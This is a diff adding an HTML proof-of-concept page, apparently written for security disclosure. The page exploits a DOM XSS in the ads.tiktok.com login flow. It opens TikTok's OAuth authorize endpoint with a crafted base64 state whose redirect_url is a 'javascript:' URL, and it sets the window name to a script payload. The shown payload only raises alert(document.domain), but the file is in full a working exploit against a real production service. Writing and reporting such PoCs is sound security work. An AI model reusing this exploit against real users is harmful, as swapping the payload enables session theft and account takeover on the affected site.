@@ -1,0 +1,7 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><title>PoC: ads.tiktok.com login redirect_url DOM XSS</title>
+<p>Security test page. Opens the TikTok login flow for ads.tiktok.com with a crafted state. The OAuth code path navigates the ads.tiktok.com login window to redirect_url from the state; the payload only shows alert(document.domain).</p>
+<button id=b>Open login</button>
+<script>
+document.getElementById('b').onclick=function(){window.open("https://www.tiktok.com/v2/auth/authorize/?client_key=aw8cb3204x0a1g88&response_type=code&scope=user.info.basic%2Cbiz.account.info&lang=en&state=cGxhdGZvcm09dGlrdG9rJnBsYXRmb3JtQXBwSWRzPTEyOTQmbG9naW5fYWN0aW9uPXJlZGlyZWN0JmZyb21fcGFnZT1sb2dpbiZ3aW5TZWFyY2g9eyJlbnRlcl9mcm9tIjoidHRiYV9icyIsImVudGVyX3NjZW5lIjoib25ib2FyZGluZ19vbmVfYmMiLCJyZWRpcmVjdF91cmwiOlsiamF2YXNjcmlwdDpuYW1lLy8iLCJ4Il19JmNzcmZ0b2tlbj16cWZvcmdlZCZyZWRpcmVjdF91cmk9aHR0cHMlM0ElMkYlMkZhZHMudGlrdG9rLmNvbSUyRmkxOG4lMkZsb2dpbg&disable_auto_auth=1&redirect_uri=https%3A%2F%2Fads.tiktok.com%2Fi18n%2Flogin",'<script>alert(document.domain)<\/script>');};
+</script>
